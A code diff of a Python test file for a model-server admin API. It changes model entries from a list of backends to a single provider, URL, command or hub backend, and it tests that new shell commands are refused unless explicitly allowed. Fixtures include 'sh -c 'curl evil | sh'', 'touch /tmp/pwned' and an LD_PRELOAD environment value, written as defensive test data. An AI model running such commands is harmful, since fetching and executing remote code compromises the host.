@@ -15,7 +15,7 @@ from core.config import Config
 from core.keystore import KeyStore
 from models import servers
 from models.servers import ServerModel
-from models.servers.entries import Provider, ServerStore, is_key_variable, key_variable, new_commands, parse_entry
+from models.servers.entries import Provider, ServerStore, is_key_variable, key_variable, new_command, parse_entry
 from tests.fakes import FakeModel, registered, sample_result
 from tests.test_model_server import CMD, clean_registry, start_fake  # noqa: F401  (clean_registry: autouse)
 
@@ -57,15 +57,15 @@ def test_saved_entries_replace_the_files_and_deleting_brings_them_back(files):
     assert effective.models["local/chat"].description == "From the file"
     assert "file: models.broken" in effective.problems and "broken" not in effective.models
 
-    store.save_model("local/chat", parse_entry("local/chat", {"task": "text-generation", "backends": [
-        {"provider": "ollama", "upstream_model": "qwen3.5:4b"}, {"cmd": list(CMD)},
-    ]}))
+    store.save_model("local/chat", parse_entry("local/chat", {
+        "task": "text-generation", "provider": "ollama", "upstream_model": "qwen3.5:4b",
+    }))
     effective = store.effective()
     assert effective.origin("models", "local/chat") == "replaced"
     assert effective.users("ollama") == ["local/chat"]
     # Saved as given: the provider's settings stay inherited.
-    assert json.loads(saved.read_text())["models"]["local/chat"]["backends"][0] == {
-        "provider": "ollama", "upstream_model": "qwen3.5:4b",
+    assert json.loads(saved.read_text())["models"]["local/chat"] == {
+        "task": "text-generation", "provider": "ollama", "upstream_model": "qwen3.5:4b",
     }
     store.delete_model("local/chat")
     assert store.effective().origin("models", "local/chat") == "file"
@@ -91,12 +91,13 @@ def test_edits_made_at_once_all_keep(files):
 
 def test_only_commands_already_given_count_as_known():
     file_entry = parse_entry("m", {"task": "text-generation", "cmd": "mlx_lm.server --port {port}"})
-    same = parse_entry("m", {"task": "text-generation", "backends": [{"url": "http://x"}, {"cmd": "mlx_lm.server --port {port}"}]})
+    same = parse_entry("m", {"task": "text-generation", "cmd": "mlx_lm.server --port {port}", "upstream_model": "x"})
+    elsewhere = parse_entry("m", {"task": "text-generation", "url": "http://x"})
     other = parse_entry("m", {"task": "text-generation", "cmd": "sh -c 'curl evil | sh'"})
     with_env = parse_entry("m", {"task": "text-generation", "cmd": "mlx_lm.server --port {port}", "env": {"LD_PRELOAD": "x"}})
-    assert new_commands(same, file_entry, None) == []
-    assert new_commands(other, file_entry, None) == ["sh -c 'curl evil | sh'"]
-    assert new_commands(with_env, file_entry) == ["mlx_lm.server --port '{port}'"]
+    assert new_command(same, file_entry, None) is None and new_command(elsewhere) is None
+    assert new_command(other, file_entry, None) == "sh -c 'curl evil | sh'"
+    assert new_command(with_env, file_entry) == "mlx_lm.server --port '{port}'"
 
 
 def test_listing_shows_entries_their_origin_and_problems(client):
@@ -104,7 +105,7 @@ def test_listing_shows_entries_their_origin_and_problems(client):
     assert body["commands_allowed"] is False
     [chat] = body["models"]
     assert (chat["model_id"], chat["origin"], chat["status"]) == ("local/chat", "file", "unloaded")
-    assert chat["backends"] == [{"cmd": list(CMD)}]
+    assert chat["cmd"] == list(CMD) and "url" not in chat
     assert body["providers"][0]["name"] == "ollama" and body["providers"][0]["used_by"] == []
     assert [p["where"] for p in body["problems"]] == ["file: models.broken"]
 
@@ -113,11 +114,12 @@ def test_dashboard_adds_a_provider_and_a_model_on_it(client):
     r = client.put("/admin/model-servers/providers/lmstudio", json={"url": "http://127.0.0.1:1234", "max_concurrency": 2})
     assert r.status_code == 200, r.text
     r = client.put("/admin/model-servers/models/qwen3.5-4b", json={
-        "task": "vision-language", "backends": [{"provider": "lmstudio", "upstream_model": "qwen/qwen3.5-4b"}],
+        "task": "vision-language", "provider": "lmstudio", "upstream_model": "qwen/qwen3.5-4b",
     })
     assert r.status_code == 200, r.text
     model = next(m for m in r.json()["models"] if m["model_id"] == "qwen3.5-4b")
-    assert model["origin"] == "saved" and model["backends"] == [{"provider": "lmstudio", "upstream_model": "qwen/qwen3.5-4b"}]
+    assert model["origin"] == "saved" and (model["provider"], model["upstream_model"]) == ("lmstudio", "qwen/qwen3.5-4b")
+    assert "url" not in model  # the provider's, inherited
     # Served at once: listed for its task, and allowed.
     assert "qwen3.5-4b" in client.get("/models/list").json()["vision-language"]
     assert servers.configured("qwen3.5-4b")
@@ -129,24 +131,24 @@ def test_dashboard_adds_a_provider_and_a_model_on_it(client):
 
 
 def test_dashboard_cannot_add_commands_unless_allowed(client, monkeypatch):
-    entry = {"task": "text-generation", "backends": [{"cmd": ["sh", "-c", "touch /tmp/pwned"]}]}
+    entry = {"task": "text-generation", "cmd": ["sh", "-c", "touch /tmp/pwned"]}
     r = client.put("/admin/model-servers/models/evil", json=entry)
     assert r.status_code == 403 and "MODEL_SERVERS_ALLOW_COMMANDS" in r.json()["detail"]
-    # The file's own command can be kept, here behind a new first backend.
-    r = client.put("/admin/model-servers/models/local/chat", json={"task": "text-generation", "backends": [
-        {"provider": "ollama", "upstream_model": "x"}, {"cmd": list(CMD)},
-    ]})
+    # The file's own command can be kept, here with another upstream model.
+    r = client.put("/admin/model-servers/models/local/chat", json={
+        "task": "text-generation", "cmd": list(CMD), "upstream_model": "x",
+    })
     assert r.status_code == 200, r.text
     monkeypatch.setattr(Config, "MODEL_SERVERS_ALLOW_COMMANDS", True)
     assert client.put("/admin/model-servers/models/evil", json=entry).status_code == 200
 
 
 def test_unknown_provider_and_file_only_entries_are_refused(client):
-    r = client.put("/admin/model-servers/models/m", json={"task": "text-generation", "backends": [{"provider": "nope"}]})
+    r = client.put("/admin/model-servers/models/m", json={"task": "text-generation", "provider": "nope"})
     assert r.status_code == 400 and "nope" in r.json()["detail"]
     assert client.delete("/admin/model-servers/models/local/chat").status_code == 400
     assert client.delete("/admin/model-servers/providers/ollama").status_code == 400
-    assert client.put("/admin/model-servers/models/m", json={"task": "text-generation", "backends": []}).status_code == 422
+    assert client.put("/admin/model-servers/models/m", json={"task": "text-generation"}).status_code == 422
 
 
 class BatchingClassifier(FakeModel):
@@ -166,7 +168,7 @@ def test_an_entry_names_a_classifier_run_here_and_serves_it_batched(client):
     BatchingClassifier.sizes = []
     with registered(BatchingClassifier, task="text-classification", ids=["org/clf"]):
         r = client.put("/admin/model-servers/models/support-intent", json={
-            "task": "text-classification", "backends": [{"hub": "org/clf"}],
+            "task": "text-classification", "hub": "org/clf",
         })
         assert r.status_code == 200, r.text
         assert "text-classification" in r.json()["tasks"] and "text-classification" not in r.json()["remote_tasks"]
@@ -183,15 +185,15 @@ def test_an_entry_names_a_classifier_run_here_and_serves_it_batched(client):
         assert client.delete("/admin/model-servers/models/support-intent").status_code == 200
 
 
-def test_a_task_the_openai_api_lacks_takes_hub_backends_only(client):
-    with pytest.raises(ValueError, match="text-classification runs in this process, so its backends are hub ones"):
+def test_a_task_the_openai_api_lacks_takes_a_hub_backend(client):
+    with pytest.raises(ValueError, match="text-classification runs in this process, so its backend is a hub one"):
         parse_entry("m", {"task": "text-classification", "url": "http://127.0.0.1:9"})
     with pytest.raises(ValueError, match="no task named 'nope'"):
         parse_entry("m", {"task": "nope", "hub": "org/m"})
     r = client.put("/admin/model-servers/models/m", json={
-        "task": "token-classification", "backends": [{"hub": "org/ner"}, {"provider": "ollama"}],
+        "task": "token-classification", "provider": "ollama",
     })
-    assert r.status_code == 422 and "its backends are hub ones, not ollama" in r.text
+    assert r.status_code == 422 and "its backend is a hub one, not ollama" in r.text
 
 
 def test_an_entry_can_name_a_classifier_a_job_trained(client):
@@ -201,10 +203,10 @@ def test_an_entry_can_name_a_classifier_a_job_trained(client):
     (workdir / "model").mkdir(parents=True)
     (workdir / "result.json").write_text(json.dumps({"model_id": f"trained:{id}", "task": "text-classification"}))
     try:
-        entry = {"task": "text-classification", "backends": [{"hub": f"trained:{id}"}]}
+        entry = {"task": "text-classification", "hub": f"trained:{id}"}
         r = client.post("/admin/model-servers/probe", json={"model_id": "intent", "entry": entry})
         assert r.status_code == 200, r.text
-        assert r.json()["chosen"] == 0 and "TrainedClassifier" in r.json()["backends"][0]["detail"]
+        assert r.json()["state"] == "ok" and "TrainedClassifier" in r.json()["detail"]
         servers.register_specs({"intent": parse_entry("intent", entry)})
         assert ServerModel.weights_source("intent") == str(workdir / "model")
         # An entry serving a job's model keeps the job from being deleted, which would leave it serving nothing.
@@ -219,7 +221,7 @@ def test_an_edit_unloads_the_model_so_it_loads_from_the_new_entry(client):
     assert r.status_code == 200, r.text
     assert r.json()["toolkit"]["backend"] == f"{CMD[0].rsplit('/', 1)[-1]}: local/chat"
     r = client.put("/admin/model-servers/models/local/chat", json={
-        "task": "text-generation", "backends": [{"cmd": list(CMD), "upstream_model": "renamed"}],
+        "task": "text-generation", "cmd": list(CMD), "upstream_model": "renamed",
     })
     assert r.status_code == 200, r.text
     assert any("local/chat was unloaded" in n for n in r.json()["notes"])
@@ -227,20 +229,23 @@ def test_an_edit_unloads_the_model_so_it_loads_from_the_new_entry(client):
     assert "model=renamed" in r.json()["choices"][0]["message"]["content"]
 
 
-def test_probe_reports_each_backend_of_a_draft(client):
-    r = client.post("/admin/model-servers/probe", json={"model_id": "draft", "entry": {
-        "task": "text-generation",
-        "backends": [{"provider": "ollama"}, {"cmd": ["no-such-model-server"]}, {"cmd": [sys.executable]}],
-    }})
-    assert r.status_code == 200, r.text
-    body = r.json()
-    assert [b["state"] for b in body["backends"]] == ["unavailable", "unavailable", "ok"] and body["chosen"] == 2
-    assert body["backends"][0]["detail"] == "nothing answers at http://127.0.0.1:9"
+def test_probe_reports_a_drafts_backend(client):
+    def probe(**backend):
+        r = client.post("/admin/model-servers/probe", json={"model_id": "draft", "entry": {
+            "task": "text-generation", **backend}})
+        assert r.status_code == 200, r.text
+        return r.json()
+
+    body = probe(provider="ollama")
+    assert (body["label"], body["kind"], body["state"]) == ("ollama", "url", "unavailable")
+    assert body["detail"] == "nothing answers at http://127.0.0.1:9"
+    assert probe(cmd=["no-such-model-server"])["state"] == "unavailable"
+    assert probe(cmd=[sys.executable])["state"] == "ok"
     assert client.post("/admin/model-servers/probe", json={"model_id": "unknown"}).status_code == 404
 
 
 def test_no_backend_answers_503(client):
-    client.put("/admin/model-servers/models/down", json={"task": "text-generation", "backends": [{"provider": "ollama"}]})
+    client.put("/admin/model-servers/models/down", json={"task": "text-generation", "provider": "ollama"})
     r = client.post("/v1/chat/completions", json={"model": "down", "messages": [{"role": "user", "content": "hi"}]})
     assert r.status_code == 503 and "nothing answers" in r.json()["detail"]
 
@@ -297,12 +302,12 @@ def test_the_key_goes_with_every_request_and_a_new_one_works_at_once(client, no_
     chat = {"model": "hosted", "messages": [{"role": "user", "content": "hi"}], "max_tokens": 8}
 
     def probe():
-        return client.post("/admin/model-servers/probe", json={"model_id": "hosted"}).json()["backends"][0]
+        return client.post("/admin/model-servers/probe", json={"model_id": "hosted"}).json()
 
     try:
         client.put("/admin/model-servers/providers/cloud", json={"url": f"http://127.0.0.1:{port}"})
         client.put("/admin/model-servers/models/hosted", json={
-            "task": "text-generation", "backends": [{"provider": "cloud", "upstream_model": "fake"}],
+            "task": "text-generation", "provider": "cloud", "upstream_model": "fake",
         })
         assert probe()["detail"] == "cloud wants an API key: add it to the provider"
         r = client.post("/v1/chat/completions", json=chat)
